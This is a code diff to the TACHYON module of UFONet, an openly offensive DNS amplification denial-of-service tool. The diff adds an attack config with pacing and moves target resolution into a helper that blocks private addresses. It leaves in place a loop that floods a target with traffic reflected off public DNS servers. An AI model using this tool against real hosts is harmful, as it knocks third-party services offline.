@@ -9,6 +9,7 @@ You should have received a copy of the GNU General Public License along
 with UFONet; if not, write to the Free Software Foundation, Inc., 51
 Franklin St, Fifth Floor, Boston, MA  02110-1301  USA
 """
+from core.mods._attack_common import AttackConfig, AttackError, resolve_target_ip
 from core._target import target_host_port
 import sys, random
 try:
@@ -31,7 +32,8 @@ def randIP():
     ip = ".".join(map(str, (random.randint(0,255)for _ in range(4))))
     return ip
 
-def dnsize(ip, port, rounds):
+def dnsize(ip, port, rounds, cfg=None):
+    cfg = cfg if cfg is not None else AttackConfig()
     n=0
     try: # (DNS) Amplification attack uses publically accessible DNS servers to flood a target with DNS response traffic
         with open(dns_file) as f: # extract OpenDNS servers from file
@@ -39,6 +41,7 @@ def dnsize(ip, port, rounds):
         f.close()
         p_num=0
         for x in range (0,int(rounds)):
+            cfg.pace()
             try:
                 n=n+1
                 print("[Info] [AI] [TACHYON] Shooting 'crystal' ["+str(n)+"] and unloading laser on it! -> [REFLECTING!]")
@@ -58,23 +61,13 @@ def dnsize(ip, port, rounds):
         print("[Error] [AI] [TACHYON] Failing to engage... -> Is still target online? -> [Checking!]")
 
 class TACHYON(object):
-    def attacking(self, target, rounds):
+    def attacking(self, target, rounds, config=None):
+        cfg = config if config is not None else AttackConfig()
         print("[Info] [AI] DNS Amplification (TACHYON) is ready to fire: [" , rounds, "crystals ]")
         target, port = target_host_port(target)
         try:
-            ip = socket.gethostbyname(target)
-        except Exception:
-            try:
-                import dns.resolver
-                r = dns.resolver.Resolver()
-                from core._dns_pool import random_resolvers; r.nameservers = random_resolvers(2)
-                url = urlparse(target)
-                a = r.resolve(url.netloc, "A") # A record
-                for rd in a:
-                    ip = str(rd)
-            except Exception:
-                ip = target
-        if ip == "127.0.0.1" or ip == "localhost":
-            print("[Info] [AI] [TACHYON] Sending message '1/0 %====D 2 Ur ;-0' to 'localhost' -> [OK!]\n")
+            ip = resolve_target_ip(target, allow_private=cfg.allow_private)
+        except AttackError as _gate:
+            print("[Error] [AI] [TACHYON] " + str(_gate))
             return
-        dnsize(ip, port, rounds) # attack with TACHYON using threading
+        dnsize(ip, port, rounds, cfg) # attack with TACHYON using threading
